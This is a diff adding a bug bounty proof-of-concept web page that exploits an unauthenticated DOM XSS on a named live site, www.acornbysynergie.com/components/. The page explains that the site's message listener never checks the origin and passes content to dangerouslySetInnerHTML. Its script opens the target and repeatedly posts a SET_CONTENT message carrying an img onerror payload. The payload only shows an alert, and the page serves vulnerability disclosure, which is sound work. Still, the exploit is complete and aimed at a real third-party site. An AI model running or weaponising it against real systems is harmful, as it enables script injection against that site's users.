@@ -1,0 +1,78 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>YWH Bug Bounty - acornbysynergie.com /components/ postMessage PoC</title>
+<meta name="robots" content="noindex,nofollow">
+<style>
+ body{font:16px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;max-width:860px;margin:0 auto;padding:28px;color:#1b1b1f}
+ h1{font-size:21px;border-bottom:3px solid #c2185b;padding-bottom:9px}
+ code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,monospace}
+ pre{background:#263238;color:#eceff1;padding:12px;border-radius:6px;overflow-x:auto;font-size:13px}
+ button{font-size:19px;padding:15px 28px;border-radius:7px;border:1px solid #888;background:#eceff1;cursor:pointer}
+ button:hover{background:#dfe4e6}
+ #log{background:#f5f5f5;border:1px solid #ddd;border-radius:6px;padding:12px;min-height:90px;white-space:pre-wrap;font-size:13px}
+ .note{background:#fff8e1;border-left:5px solid #f9a825;padding:11px 14px;border-radius:4px;margin:14px 0}
+ .ok{background:#e8f5e9;border-left:5px solid #2e7d32;padding:11px 14px;border-radius:4px;margin:14px 0}
+ ol{padding-left:22px}
+</style>
+
+<h1>YWH Bug Bounty &mdash; unauthenticated DOM XSS on <code>www.acornbysynergie.com/components/</code></h1>
+
+<p>This page is the attacker origin. It is hosted on <code>nguyenkhai98.github.io</code>, which is a
+different origin from the target, so a successful run proves the target's <code>message</code> listener
+accepts content from any origin.</p>
+
+<div class="note"><b>Please allow pop-ups for this page.</b> The attack opens the target in a new window,
+which browsers only permit as a result of your click. If the log below says the pop-up was blocked, click
+the pop-up icon in the address bar, allow it, and press the button again.</div>
+
+<p><button id="go">Run the PoC</button></p>
+
+<div id="log">(log appears here)</div>
+
+<h3>What the button does</h3>
+<ol>
+<li>Opens <code>https://www.acornbysynergie.com/components/</code> in a new window.</li>
+<li>Posts this message to it, repeatedly for about 9 seconds so the target's React app has time to mount
+its listener:</li>
+</ol>
+<pre id="payloadview"></pre>
+<p>Expected result: an <code>alert</code> dialog in the new window reading
+<code>www.acornbysynergie.com</code>, i.e. <code>document.domain</code> of the target, printed by script
+this page supplied.</p>
+
+<h3>Why it works</h3>
+<p>The target page's own bundle
+(<code>/_next/static/chunks/pages/components-42b2545807c9b5a3.js</code>) registers:</p>
+<pre>window.addEventListener("message", function (e) {
+  if (e.data)
+    if ("SET_CONTENT" === e.data.type) { var t = JSON.parse(e.data.message); n(t); }
+})</pre>
+<p><code>e.origin</code> is never read. The parsed JSON is handed to the SourceFlow renderer in
+<code>/_next/static/chunks/552.133e93dbec997218.js</code>, which contains 33
+<code>dangerouslySetInnerHTML</code> sites; the <code>Content</code> component writes its
+<code>props.content</code> straight into one of them. The host sends no
+<code>Content-Security-Policy</code>.</p>
+
+<div class="ok">The only payload used here is <code>alert(document.domain)</code>. This page stores
+nothing, sends nothing anywhere, and reads no data from the target.</div>
+
+<script>
+const PAYLOAD = [{component:"Content", props:{content:"<img src=x onerror=alert(document.domain)>"}}];
+const MSG = {type:"SET_CONTENT", message: JSON.stringify(PAYLOAD)};
+document.getElementById('payloadview').textContent = JSON.stringify(MSG, null, 2);
+const log = m => { const e=document.getElementById('log');
+  if(e.textContent.startsWith('(log')) e.textContent=''; e.textContent += m + "\n"; };
+document.getElementById('go').addEventListener('click', function () {
+  const w = window.open("https://www.acornbysynergie.com/components/", "_blank");
+  if (!w) { log("window.open returned null: the browser blocked the pop-up."); 
+            log("Allow pop-ups for this page and press the button again."); return; }
+  log("Opened https://www.acornbysynergie.com/components/ in a new window.");
+  let n = 0;
+  const t = setInterval(function () {
+    n++;
+    try { w.postMessage(MSG, "*"); log("posted SET_CONTENT #" + n); }
+    catch (err) { log("post failed: " + err); }
+    if (n >= 15) { clearInterval(t); log("done - check the new window for the alert."); }
+  }, 600);
+});
+</script>
